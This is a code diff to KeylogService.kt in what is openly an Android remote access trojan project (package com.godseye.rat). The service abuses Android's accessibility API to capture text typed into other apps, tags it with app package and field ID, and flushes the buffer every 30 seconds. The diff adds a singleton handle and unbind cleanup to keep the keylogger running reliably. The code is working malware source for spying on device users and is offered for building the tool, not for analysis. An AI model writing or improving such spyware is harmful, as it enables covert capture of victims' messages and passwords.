@@ -1,7 +1,9 @@
+// language: Kotlin, file: rat-apk/app/src/main/java/com/godseye/rat/KeylogService.kt
 package com.godseye.rat
 
 import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.AccessibilityServiceInfo
+import android.content.Intent
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
 import org.json.JSONObject
@@ -13,12 +15,19 @@ import java.util.concurrent.TimeUnit
 
 class KeylogService : AccessibilityService() {
 
+    companion object {
+        @Volatile
+        var instance: KeylogService? = null
+            private set
+    }
+
     private val exec      = Executors.newSingleThreadScheduledExecutor()
     private val buffer    = StringBuilder()
     private var lastPkg   = ""
     private var lastField = ""
 
     override fun onServiceConnected() {
+        instance = this
         ScreenInteract.svc = this
         val info = AccessibilityServiceInfo().apply {
             eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED or
@@ -34,13 +43,15 @@ class KeylogService : AccessibilityService() {
         exec.scheduleAtFixedRate({ flush() }, 30, 30, TimeUnit.SECONDS)
     }
 
+    override fun onUnbind(intent: Intent?): Boolean {
+        instance = null
+        return super.onUnbind(intent)
+    }
+
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         event ?: return
         val pkg = event.packageName?.toString() ?: ""
 
-        // Get view ID from the source node — this is correct API for all SDK 24+
-        // AccessibilityEvent.viewIdResourceName does NOT exist; the field is on
-        // AccessibilityNodeInfo, accessed via event.source
         val field: String = try {
             val src: AccessibilityNodeInfo? = event.source
             src?.viewIdResourceName ?: ""
@@ -69,6 +80,7 @@ class KeylogService : AccessibilityService() {
     override fun onInterrupt() {}
 
     override fun onDestroy() {
+        instance = null
         ScreenInteract.svc = null
         exec.shutdown()
         flush()
